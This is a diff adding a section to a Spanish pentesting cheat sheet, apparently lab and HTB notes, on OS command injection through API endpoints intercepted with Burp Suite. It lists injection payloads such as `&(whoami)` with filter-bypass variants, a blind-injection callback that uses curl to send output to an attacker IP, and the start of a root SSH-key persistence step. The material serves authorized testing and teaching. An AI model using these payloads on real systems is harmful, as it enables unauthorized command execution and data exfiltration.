@@ -896,6 +896,49 @@ window.location.href = window.location.href.replace(/&/g, "%26");
 > navegador/WAF no lo trate como separador de parámetros. Úsalo para empaquetar payloads
 > (`;`, `|`, `/` → `%3B %7C %2F`) cuando un filtro los bloquea.
 
+**Inyectar `&(whoami)` desde Burp Suite (encontrar la API correcta):**
+A veces no hay un panel visible: el punto que pasa input a `system()`/`exec()` es un
+**endpoint de API** que descubres enumerando ([§1.3](#13-wfuzz--fuzzing-de-rutas-web),
+[§1.4](#14-gobuster--fuerza-bruta-de-directorios--vhostsubdominios),
+[§1.8](#18-desofuscar-js-de-una-api-con-js-beautify)) e interceptando el tráfico con
+Burp ([§4.2](#42-burp-suite--foxyproxy-interceptar-tráfico)). Cuando das con la petición
+correcta, editas el parámetro en **Proxy → Intercept** o lo mandas a **Repeater** y le
+añades el operador:
+
+```
+valorLegitimo&(whoami)
+```
+
+> `&` manda el comando legítimo a segundo plano y `(...)` ejecuta el tuyo en una
+> subshell: `ping valor&(whoami)` → corre `whoami` y su salida puede aparecer en la
+> respuesta HTTP. Es la misma familia que `cat /etc/passwd; whoami # |` de arriba
+> (máquina HTB *Sea*, [§6.4](#64-sea-htb--dashboard-root-rce)).
+
+**Variantes si hay filtros / WAF:**
+```
+;whoami
+|whoami
+$(whoami)
+`whoami`
+%0awhoami
+%26(whoami)
+```
+Listas completas: `Command Injection` en PayloadsAllTheThings ([§10.2](#102-qué-carpeta-usar-según-la-fase)).
+
+**Caveats importantes:**
+- En **query string** o en un body `application/x-www-form-urlencoded`, `&` es el
+  **separador de parámetros**: un `&` literal parte tu payload en otro campo. Codifícalo
+  como `%26` (o usa Burp `Ctrl+U` / "URL-encode as you type") para que el servidor
+  reciba el `&` dentro del valor. Es exactamente el truco de URL-encoding de más arriba.
+- **Burp es donde ves y editas la petición**; la ejecución ocurre en el servidor, en ese
+  endpoint de API. Encontrar la API correcta es la mitad del trabajo.
+- Si la respuesta **no refleja** la salida (blind), confirma con temporización
+  (`&(sleep 5)`) o con un callback: `&(curl http://TU_IP/?u=$(whoami))` contra tu
+  listener/[servidor HTTP](#31-servidor-http-con-python).
+- Compara siempre con la petición original: mismo `Content-Type`, mismas cookies/token,
+  y reenvía desde Repeater para iterar rápido sin recapturar el navegador.
+- Solo en equipos propios o laboratorios autorizados.
+
 **Escritura de clave SSH → root persistente (authorized_keys):**
 Si el dashboard corre como **root**, inyectas un comando que descarga tu clave pública
 y la deja en `authorized_keys` de root:
